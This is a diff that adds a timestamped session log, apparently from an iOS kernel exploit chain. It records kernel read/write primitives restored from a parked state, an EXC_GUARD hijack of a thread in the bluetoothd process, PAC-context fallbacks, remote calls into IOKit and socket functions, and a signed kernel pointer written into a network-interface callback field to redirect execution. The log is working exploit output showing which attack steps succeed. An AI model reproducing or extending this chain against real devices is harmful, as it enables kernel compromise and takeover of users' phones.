@@ -1,0 +1,52 @@
+# kslop chain session 2026-12-21 23:59:51
+[23:59:51.301] [BLUETOOTH_SELECTOR] Acquiring or reusing the shared physical KRW generation. The probe wakes and binds the genuine bluetoothd task through the proved one-thread identity RemoteCall path, opens IOUserEthernetResource there, and invokes selector 0 through the shared bounded AAPCS64 stack-argument API. It observes the stock selector-created callback, verifies an existing IA/0xe4fe signed kmod_start donor and its idle dispatch slot, then copies that signed pointer into only the mutable ifnet+0x2a8 callback qword. A pass requires two fresh exact-ifindex AF_INET groups to reject with the stock callback, one to succeed while armed, and the untouched control group to reject again after exact restoration. No protected static page is written. This is a bounded fixed-ABI chosen-existing-PC canary, not chosen registers, general kcall, provider, task-control, or RX admission.
+[23:59:51.301] [KRW] not ready: missing sockets control=-1 rw=-1
+[23:59:51.302] [KRW] not ready: missing sockets control=-1 rw=-1
+[23:59:51.306] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.306] [KRW] recovered pair activation checksum-read=1 canonical=1 zero-normalized=0 activated=1 nodefunct=1 link=1 checksum=1 rw=1
+[23:59:51.306] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.307] [PERSIST] recovered FD socket identity exact=1 control-glob=0xffffffdedaefe848 rw-glob=0xffffffdedaefe8a0
+[23:59:51.309] [PERSIST] current-generation anchor verified=1 metadata=1 committed=1 next=1 lookup=1 duplicate=1 fileglob=1 stage=verified-current-generation
+[23:59:51.311] [PERSIST] current-generation anchor verified=1 metadata=1 committed=1 next=1 lookup=1 duplicate=1 fileglob=1 stage=verified-current-generation
+[23:59:51.311] [PERSIST] reusable recovery grant pair proven generation=aed6cfb2-ca7c-41e0-ad81-4b82bfa1ede7 serial=1; no token rotation or RemoteCall ran
+[23:59:51.311] [PERSIST] recovery finished result=recovered stage=recovered
+[23:59:51.311] [OK] KRW restored from parked state — skipped full exploit chain.
+[23:59:51.314] [SETTINGS] kexploit_opa334 outcome=1
+[23:59:51.314] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.314] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.314] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.314] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.314] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.323] [KRW] socket defunct protection control=1 rw=1 parked=1 verified=1
+[23:59:51.326] [RemoteCall] Found bluetoothd in kernel (pid=100) — preparing EXC_GUARD thread hijack.
+[23:59:51.326] [RemoteCall] bluetoothd thread snapshot total=14 desired-guards=1 candidate-order=14 strategy=identity-oldest-main-first-with-fallback
+[23:59:51.326] [RemoteCall] bootstrap candidate attempt=1/14 snapshot-index=0/14 priority=primary thread=0xffffffe18a9fd2a0
+[23:59:51.534] [RemoteCall] bluetoothd bootstrap armed=1 desired=1 attempts=1
+[23:59:51.535] [RemoteCall] EXC_GUARD injected on 1 thread(s) — waiting for trap.
+[23:59:51.535] [RemoteCall] Target threads armed — issuing bootstrap provoker.
+[23:59:51.542] [RemoteCall] identity bootstrap bound exact target thread=0xffffffe18a9fd2a0 port=0x1f707 task=0xffffffdfbd6ab408 task-port=0x1640f trap=0x248da9440; future exceptions use validated identity delivery.
+[23:59:51.542] [RemoteCall] Thread trapped — hijacking execution inside bluetoothd.
+[23:59:51.542] [thread_convert_sign_state_for_target:160] thread state conversion failed: 0x4 count=68 flags=0x80000000/0
+[23:59:51.542] [RemoteCall] identity-delivered public converter rejected the cross-task right thread=0xffffffe18a9fd2a0 port=0x1f707 pc=0x248da9440 lr=0x248da9440; trying the existing physical KRW PAC-context fallback
+[23:59:51.556] [RemoteCall] staged target stack in place function=getpid raw-sp=0x350a016ee15c60 canonical-sp=0x16ee15c60 words=2
+[23:59:51.560] [do_remote_call_temp_with_stack_args_internal:1568] IOServiceOpen func's retValue = 0x0(0)
+[23:59:51.560] [do_remote_call_temp_with_stack_args_internal:1568] IOConnectGetService func's retValue = 0x0(0)
+[23:59:51.560] [do_remote_call_temp_with_stack_args_internal:1568] IOObjectConformsTo func's retValue = 0x1(1)
+[23:59:51.560] [do_remote_call_temp_with_stack_args_internal:1568] IORegistryEntryGetRegistryEntryID func's retValue = 0x0(0)
+[23:59:51.561] [RemoteCall] staged target stack in place function=IOConnectCallMethod raw-sp=0x350a016ee15c60 canonical-sp=0x16ee15c60 words=2
+[23:59:51.562] [do_remote_call_temp_with_stack_args_internal:1568] IOConnectCallMethod func's retValue = 0x0(0)
+[23:59:51.618] [do_remote_call_temp_with_stack_args_internal:1568] __error func's retValue = 0x20b1772ac(8776020652)
+[23:59:51.619] [do_remote_call_temp_with_stack_args_internal:1568] socket func's retValue = 0x1f(31)
+[23:59:51.619] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.619] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.620] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.620] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.620] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0x0(0)
+[23:59:51.621] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0x0(0)
+[23:59:51.621] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.621] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.621] [do_remote_call_temp_with_stack_args_internal:1568] setsockopt func's retValue = 0xffffffffffffffff(18446744073709551615)
+[23:59:51.622] [do_remote_call_temp_with_stack_args_internal:1568] close func's retValue = 0x0(0)
+[23:59:51.624] [do_remote_call_temp_with_stack_args_internal:1568] IOServiceClose func's retValue = 0x0(0)
+[23:59:51.624] [do_remote_call_temp_with_stack_args_internal:1568] munmap func's retValue = 0x0(0)
+[23:59:51.627] [BLUETOOTH_SELECTOR] result=physical-bluetooth-iouserethernet-selector-zero-signed-donor-chosen-pc-callback-consumption-lifecycle-proved failure-stage= target-pid=100 selector=0 cookie=0x00000001000770d9 interface=c2612/0x00000001000770d9 check-multi=0xfffffff03771844c stock=yes donor=yes consumed=yes field-restore=yes/yes ifindex=38 baseline=-1/47 armed=0/0 post=-1/47 stack-calls=2 stack-words=4 stack-failures=0 removed=yes cleanup=yes kcall=no report=/var/mobile/Containers/Data/Application/939E6573-82EA-4C27-8015-1B4CF21D9794/Documents/CNDPhysicalBluetoothIOUserEthernetSelectorProbe.json
